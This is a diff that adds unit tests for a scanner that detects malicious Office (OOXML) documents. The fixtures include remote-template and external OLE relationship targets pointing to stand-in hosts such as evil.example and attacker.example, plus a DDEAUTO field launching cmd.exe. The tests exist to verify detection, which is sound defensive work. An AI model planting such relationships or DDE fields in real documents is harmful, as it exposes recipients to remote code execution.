@@ -138,3 +138,26 @@ test('Python_Ctypes_Shellcode_Loader: allocate, copy, run', () => {
   // Ordinary ctypes use: a buffer copy, no executable memory.
   assert.ok(!fired('import ctypes\nctypes.memmove(dst, src, n)\nlib = ctypes.CDLL("libc.so.6")\n', 'py').has('Python_Ctypes_Shellcode_Loader'));
 });
+
+test('OOXML relationship rules judge each relationship', () => {
+  const rels = body => 'PK\x03\x04' + '\0'.repeat(26) + '<?xml version="1.0"?><Relationships>' + body + '</Relationships>';
+  const R = (type, target, ext = ' TargetMode="External"') => `<Relationship Id="rId9" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/${type}" Target="${target}"${ext}/>`;
+  const hits = b => fired(rels(b), 'docx');
+  // Template on the author's own disk, ordinary hyperlinks: nothing.
+  const benign = hits(R('attachedTemplate', 'file:///C:\\Users\\me\\Templates\\Normal.dotm') + R('hyperlink', 'https://example.com/') + R('oleObject', 'embeddings/oleObject1.bin', ''));
+  for (const r of ['Office_Remote_Template_Injection', 'Office_External_OLE_Link', 'Office_External_Relationship']) assert.ok(!benign.has(r), r);
+  assert.ok(hits(R('attachedTemplate', 'https://evil.example/t.dotm')).has('Office_Remote_Template_Injection'));
+  assert.ok(hits(R('attachedTemplate', '\\\\203.0.113.5\\share\\t.dotm')).has('Office_Remote_Template_Injection'));
+  assert.ok(hits(R('frame', 'http://evil.example/f.html')).has('Office_Remote_Template_Injection'));
+  assert.ok(hits(R('oleObject', 'http://evil.example/p.rtf')).has('Office_External_OLE_Link'));
+  assert.ok(hits(R('image', '\\\\attacker.example\\s\\a.png')).has('Office_External_Relationship'));
+  // Attribute order doesn't matter.
+  assert.ok(hits('<Relationship Target="https://evil.example/t.dotm" TargetMode="External" Id="r" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate"/>').has('Office_Remote_Template_Injection'));
+});
+
+test('OOXML_DDE_Field_Code: DDE or remote include, not every field', () => {
+  const doc = x => 'PK\x03\x04' + '\0'.repeat(26) + '<w:document><w:body><w:p><w:r>' + x + '</w:r></w:p></w:body></w:document>';
+  assert.ok(fired(doc('<w:instrText xml:space="preserve"> DDEAUTO c:\\\\windows\\\\system32\\\\cmd.exe "/k calc"</w:instrText>'), 'docx').has('OOXML_DDE_Field_Code'));
+  assert.ok(fired(doc('<w:instrText> INCLUDEPICTURE "https://evil.example/p.png" \\* MERGEFORMATINET </w:instrText>'), 'docx').has('OOXML_DDE_Field_Code'));
+  assert.ok(!fired(doc('<w:instrText> QUOTE "x" </w:instrText><w:instrText> PAGE </w:instrText><w:instrText> INCLUDEPICTURE "media/a.png" </w:instrText>'), 'docx').has('OOXML_DDE_Field_Code'));
+});
